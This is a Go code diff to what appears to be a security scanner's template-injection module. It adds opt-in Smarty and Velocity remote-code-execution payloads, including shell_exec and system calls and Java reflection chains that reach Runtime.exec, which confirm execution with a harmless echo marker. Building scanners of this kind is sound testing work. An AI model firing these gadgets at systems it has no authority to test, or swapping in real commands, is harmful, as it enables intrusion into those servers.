@@ -211,6 +211,105 @@ var rceEscalationPayloads = map[string][]rceEscalationEntry{
 	},
 }
 
+// aggressiveRCEEscalationPayloads holds the Smarty and Velocity RCE
+// gadgets that are ONLY attempted when the caller passes aggressive=true
+// (scope.EnableAggressiveExploit). These two engines are deliberately
+// kept out of the always-on rceEscalationPayloads above because their
+// reliable gadgets are version/deployment-dependent (Smarty's {php} tag
+// was removed in 3.1, and whether a modifier runs as a raw PHP function
+// depends on whether a Security policy is set; Velocity's class-walk
+// reach to java.lang.Runtime depends on the engine version and whether
+// Velocity Tools' ClassTool is in scope) -- so they will frequently NOT
+// fire, which is correct, not a bug. With aggressive=false this map is
+// never consulted, so the module's default behavior is byte-for-byte
+// unchanged (Smarty/Velocity stay at "confirmed SSTI, verify manually").
+//
+// Every entry still obeys this package's FP-safe-by-design confirmation
+// bar: a Smarty gadget echoes a shell-arithmetic product (shell_exec/
+// system genuinely spawn /bin/sh, so arithmeticEchoConfirmed applies,
+// identical to the Jinja2/Twig/ERB entries above), and a Velocity gadget
+// echoes a plain random marker confirmed by commandActuallyRan's
+// reflection-stripping (Java's Runtime.exec spawns the process DIRECTLY
+// with no shell, so a "$((a*b))" expression would never expand -- the
+// exact same reason the Freemarker entry above uses a plain marker
+// instead of a shell-arithmetic one). Exploited:true is still only ever
+// set on real evaluated output, never on reflection or mere acceptance.
+var aggressiveRCEEscalationPayloads = map[string][]rceEscalationEntry{
+	"Smarty { }": {
+		// Smarty < 3.1: the {php} tag ran raw PHP inline. shell_exec
+		// spawns a real /bin/sh -c, so the arithmetic expansion evaluates.
+		{useArithmetic: true, build: func(expr string) string {
+			return fmt.Sprintf(`{php}echo shell_exec("echo %s");{/php}`, expr)
+		}},
+		// Smarty 3.1+ with no Security policy set: a modifier is applied
+		// as a direct PHP function call, so piping a string through
+		// shell_exec runs it -- a documented Smarty SSTI->RCE that needs
+		// no {php} tag. This is the practical stand-in for the
+		// {function}/{$smarty.template_object}/self:: sandbox-escape
+		// family: those published escapes mostly reach a FILE READ
+		// (self::getStreamVariable) or a file WRITE (Smarty_Internal_
+		// Write_File::writeFile, a webshell drop) -- neither can produce
+		// the unique computed-product echo this package requires for an
+		// FP-safe RCE confirmation, and a file write is barred by the
+		// benign-only constraint, so the modifier-as-PHP-function form is
+		// used instead.
+		{useArithmetic: true, build: func(expr string) string {
+			return fmt.Sprintf(`{"echo %s"|shell_exec}`, expr)
+		}},
+		// system() exposed as a callable (a registered PHP function /
+		// plugin) -- another documented Smarty gadget; system() also
+		// spawns a real shell.
+		{useArithmetic: true, build: func(expr string) string {
+			return fmt.Sprintf(`{system("echo %s")}`, expr)
+		}},
+	},
+	"Velocity #set": {
+		// Classic Velocity sandbox escape: walk from a bound String
+		// instance's getClass() to java.lang.Runtime, exec the real echo
+		// binary, then read the process's stdout back through a Scanner so
+		// the marker actually lands in the response. Runtime.exec spawns
+		// the process directly (no shell), so a plain random marker +
+		// reflection-stripping confirmation is used, exactly like the
+		// Freemarker entry above -- a "$((a*b))" expression would print
+		// literally, never expand.
+		{useArithmetic: false, build: func(marker string) string {
+			return fmt.Sprintf(`#set($x="")`+
+				`#set($rt=$x.getClass().forName("java.lang.Runtime"))`+
+				`#set($proc=$rt.getMethod("getRuntime").invoke(null).exec("echo %s"))`+
+				`#set($is=$proc.getInputStream())`+
+				`#set($sc=$x.getClass().forName("java.util.Scanner").getConstructor($x.getClass().forName("java.io.InputStream")).newInstance($is).useDelimiter("\A"))`+
+				`$sc.next()`, marker)
+		}},
+		// Variant for apps that expose Velocity Tools' ClassTool as $class
+		// (common in older Velocity deployments) -- same direct-exec +
+		// Scanner readout of the marker.
+		{useArithmetic: false, build: func(marker string) string {
+			return fmt.Sprintf(`#set($rt=$class.inspect("java.lang.Runtime").type)`+
+				`#set($proc=$rt.getRuntime().exec("echo %s"))`+
+				`#set($sc=$class.inspect("java.util.Scanner").type.getConstructor($class.inspect("java.io.InputStream").type).newInstance($proc.getInputStream()).useDelimiter("\A"))`+
+				`$sc.next()`, marker)
+		}},
+	},
+}
+
+// escalationEntries returns the RCE-escalation payloads to try for
+// famName: always the default (always-on) set, plus the aggressive-only
+// Smarty/Velocity gadgets when aggressive is set. With aggressive=false
+// this is identical to a plain rceEscalationPayloads[famName] lookup, so
+// the default code path is unchanged.
+func escalationEntries(famName string, aggressive bool) []rceEscalationEntry {
+	entries := rceEscalationPayloads[famName]
+	if aggressive {
+		if extra, ok := aggressiveRCEEscalationPayloads[famName]; ok {
+			combined := make([]rceEscalationEntry, 0, len(entries)+len(extra))
+			combined = append(combined, entries...)
+			combined = append(combined, extra...)
+			return combined
+		}
+	}
+	return entries
+}
+
 // escalateQueryParamRCE tries every RCE payload registered for fam
 // (there may be none, if fam has no reliable escalation payload) in
 // the same query parameter that already confirmed SSTI, stopping at
@@ -218,9 +317,9 @@ var rceEscalationPayloads = map[string][]rceEscalationEntry{
 // nil if fam has no registered payload or none of them land --
 // callers fall back to reporting the plain confirmed-SSTI finding in
 // that case.
-func escalateQueryParamRCE(ctx context.Context, client *http.Client, u *url.URL, vals url.Values, name string, fam payloadFamily, onAttempt func(string)) *Finding {
-	entries, ok := rceEscalationPayloads[fam.name]
-	if !ok {
+func escalateQueryParamRCE(ctx context.Context, client *http.Client, u *url.URL, vals url.Values, name string, fam payloadFamily, aggressive bool, onAttempt func(string)) *Finding {
+	entries := escalationEntries(fam.name, aggressive)
+	if len(entries) == 0 {
 		return nil
 	}
 	for _, entry := range entries {
@@ -251,9 +350,9 @@ func escalateQueryParamRCE(ctx context.Context, client *http.Client, u *url.URL,
 }
 
 // escalateFormFieldRCE mirrors escalateQueryParamRCE for a form field.
-func escalateFormFieldRCE(ctx context.Context, client *http.Client, actionURL, method string, baseline map[string]string, field string, fam payloadFamily, onAttempt func(string)) *Finding {
-	entries, ok := rceEscalationPayloads[fam.name]
-	if !ok {
+func escalateFormFieldRCE(ctx context.Context, client *http.Client, actionURL, method string, baseline map[string]string, field string, fam payloadFamily, aggressive bool, onAttempt func(string)) *Finding {
+	entries := escalationEntries(fam.name, aggressive)
+	if len(entries) == 0 {
 		return nil
 	}
 	for _, entry := range entries {
@@ -295,9 +394,9 @@ func escalateFormFieldRCE(ctx context.Context, client *http.Client, actionURL, m
 // endpoint's own JSON body field -- see TestAPIEndpoint's own doc
 // comment for why this delivery channel needed its own escalation path
 // rather than reusing the form-urlencoded one.
-func escalateJSONFieldRCE(ctx context.Context, client *http.Client, actionURL, method string, baseline map[string]string, field string, fam payloadFamily, onAttempt func(string)) *Finding {
-	entries, ok := rceEscalationPayloads[fam.name]
-	if !ok {
+func escalateJSONFieldRCE(ctx context.Context, client *http.Client, actionURL, method string, baseline map[string]string, field string, fam payloadFamily, aggressive bool, onAttempt func(string)) *Finding {
+	entries := escalationEntries(fam.name, aggressive)
+	if len(entries) == 0 {
 		return nil
 	}
 	for _, entry := range entries {
